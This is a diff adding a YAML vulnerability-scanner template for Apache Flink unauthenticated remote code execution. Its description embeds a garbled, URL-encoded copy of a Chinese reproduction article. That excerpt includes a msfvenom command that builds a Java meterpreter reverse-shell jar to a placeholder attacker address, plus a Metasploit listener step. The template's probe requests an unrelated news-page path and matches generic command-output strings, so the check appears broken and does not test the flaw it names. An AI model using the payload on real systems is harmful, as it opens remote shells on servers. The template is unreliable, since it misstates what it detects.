@@ -1,0 +1,111 @@
+Id:
+VulnIde: 'vuln-Tss-6220'
+Name: 'Apache Flink 未授权访问 - 远程代码命令执行 - 复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/news/858.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Flink 未授权访问 - 远程代码命令执行 - 复现
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE"%3Ehttps://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE%3C/a%3E_QPg)%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680026443382.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E好久没更新了，今天趁 1024 更新一篇，最近工作中遇到这个漏洞，今天自己来做一下这个漏洞复现。%3C/p%3E
+  %3Cp%3EApache Flink 未授权访问 - 远程代码命令执行 - 复现%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680027745034.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E一、漏洞简介%3C/p%3E
+  %3Cp%3EApache Flink Dashboard 默认没有用户权限认证。攻击者可以通过未授权的 Flink Dashboard 控制台，直接上传木马 jar 包，可远程执行任意系统命令获取服务器权限，风险极大。%3C/p%3E
+  %3Cp%3E二、影响版本%3C/p%3E
+  %3Cp%3EApache Flink <= 1.9.1(最新版本)%3C/p%3E
+  %3Cp%3E三、漏洞复现%3C/p%3E
+  %3Cp%3E1、生成反弹 jar 包%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Emsfvenom -p java/meterpreter/reverse\_tcp LHOST=XX.XX.XX.XX LPORT=4444 -f jar > rce.jar
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680028204641.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E2、msf 设置监听%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Emsf5 > use exploit/multi/handler 
+  \[\*\] Using configured payload
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12175）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112175
+  https://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE
+  https://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE%3C/a%3E_QPg
+  https://flink.apache.org/%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Flink 未授权访问 - 远程代码命令执行 - 复现
+    Description: |
+      【语料描述】Apache Flink 未授权访问 - 远程代码命令执行 - 复现
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE"%3Ehttps://mp.weixin.qq.com/s/aomCajnZVA9WlnBqTE%3C/a%3E_QPg)%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680026443382.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E好久没更新了，今天趁 1024 更新一篇，最近工作中遇到这个漏洞，今天自己来做一下这个漏洞复现。%3C/p%3E
+      %3Cp%3EApache Flink 未授权访问 - 远程代码命令执行 - 复现%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680027745034.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E一、漏洞简介%3C/p%3E
+      %3Cp%3EApache Flink Dashboard 默认没有用户权限认证。攻击者可以通过未授权的 Flink Dashboard 控制台，直接上传木马 jar 包，可远程执行任意系统命令获取服务器权限，风险极大。%3C/p%3E
+      %3Cp%3E二、影响版本%3C/p%3E
+      %3Cp%3EApache Flink <= 1.9.1(最新版本)%3C/p%3E
+      %3Cp%3E三、漏洞复现%3C/p%3E
+      %3Cp%3E1、生成反弹 jar 包%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Emsfvenom -p java/meterpreter/reverse\_tcp LHOST=XX.XX.XX.XX LPORT=4444 -f jar > rce.jar
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680028204641.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E2、msf 设置监听%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Emsf5 > use exploit/multi/handler 
+      \[\*\] Using configured payload
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12175）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12175)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12175). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
